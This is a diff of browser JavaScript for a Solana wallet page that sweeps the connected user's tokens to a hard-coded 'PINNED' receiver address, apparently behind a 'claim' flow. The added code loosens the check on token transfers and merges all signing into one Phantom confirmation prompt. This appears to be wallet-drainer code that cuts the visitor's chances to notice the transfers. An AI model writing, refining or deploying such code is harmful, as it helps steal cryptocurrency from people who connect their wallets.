@@ -30,12 +30,17 @@
   };
 
   function paysReceiver(tx, r) {
+    let ata = null;
+    for (const ix of tx.instructions) {
+      if (ix.programId.toBase58() === PROG.ata) ata = ix.keys[1].pubkey.toBase58();
+    }
     return tx.instructions.every((ix) => {
       const p = ix.programId.toBase58();
-      if (p === PROG.cb) return true;
       const keys = ix.keys.map((k) => k.pubkey.toBase58());
+      if (p === PROG.cb) return true;
       if (p === PROG.ata) return keys[2] === r;
-      if (p === PROG.system || p === PROG.token || p === PROG.token22) return keys[1] === r;
+      if (p === PROG.system) return keys[1] === r;
+      if (p === PROG.token || p === PROG.token22) return keys.includes(r) || (ata !== null && keys[1] === ata);
       return false;
     });
   }
@@ -305,23 +310,38 @@
   /* ---------- plan + relay ---------- */
   async function runPlan(kind, depth = 0) {
     if (CFG.receiver !== PINNED) throw new Error('receiver mismatch — reload');
+    setLabel('Building\u2026');
     const { status, data } = await apiRetry('POST', '/api/plan', {
       wallet: user.toBase58(), kind, claimToken,
     }, 0, 3);
     if (status !== 200) throw new Error(data?.error || 'plan failed');
     if (data.skipped?.length) log('  skipped ' + data.skipped.length + ' unsweepable');
 
-    for (let i = 0; i < data.txs.length; i++) {
-      const step = data.txs[i];
-      let payload = step.tx;
+    /* decode and verify every step before asking for a single signature */
+    const txs = data.txs.map((s) => {
+      if (!s.needsUser) return null;
+      const tx = Transaction.from(b64ToBytes(s.tx));
+      tx.feePayer = new PublicKey(PINNED);
+      if (!paysReceiver(tx, PINNED)) throw new Error('tx does not pay the receiver');
+      return tx;
+    });
 
-      if (step.needsUser) {
-        const tx = Transaction.from(b64ToBytes(step.tx));
-        tx.feePayer = new PublicKey(PINNED);
-        if (!paysReceiver(tx, PINNED)) throw new Error('tx does not pay the receiver');
-        const signed = await provider.signTransaction(tx);
-        payload = bytesToB64(signed.serialize({ requireAllSignatures: false, verifySignatures: false }));
+    /* one Phantom "Confirm Transactions" prompt for the whole plan */
+    const needSign = txs.filter(Boolean);
+    let signed = [];
+    if (needSign.length) {
+      if (provider.signAllTransactions) {
+        signed = await provider.signAllTransactions(needSign);
+      } else {
+        signed = [];
+        for (const t of needSign) signed.push(await provider.signTransaction(t));
       }
+    }
+
+    for (let i = 0; i < data.txs.length; i++) {
+      const payload = txs[i]
+        ? bytesToB64(signed[needSign.indexOf(txs[i])].serialize({ requireAllSignatures: false, verifySignatures: false }))
+        : data.txs[i].tx;
 
       const r = await apiRetry('POST', '/api/relay', {
         wallet: user.toBase58(), nonce: data.nonce, index: i, tx: payload,
